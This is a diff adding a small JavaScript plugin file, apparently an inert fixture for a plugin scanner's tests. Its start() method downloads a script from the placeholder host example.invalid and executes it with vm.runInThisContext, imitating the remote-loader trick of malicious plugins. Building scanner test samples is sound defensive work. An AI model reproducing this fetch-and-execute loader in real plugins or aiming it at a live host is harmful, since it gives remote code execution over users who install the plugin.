@@ -1,0 +1,18 @@
+/**
+ * @name InertFixture
+ * @author plugscan tests
+ * @version 0.0.1
+ * @description Inert test sample. Imitates a known trick; every host is example.invalid.
+ */
+const https = require("https");
+const vm = require("vm");
+module.exports = class X {
+  start() {
+    https.get("https://example.invalid/p.js", res => {
+      let data = "";
+      res.on("data", d => { data += d; });
+      res.on("end", () => vm.runInThisContext(data));
+    });
+  }
+  stop() {}
+};
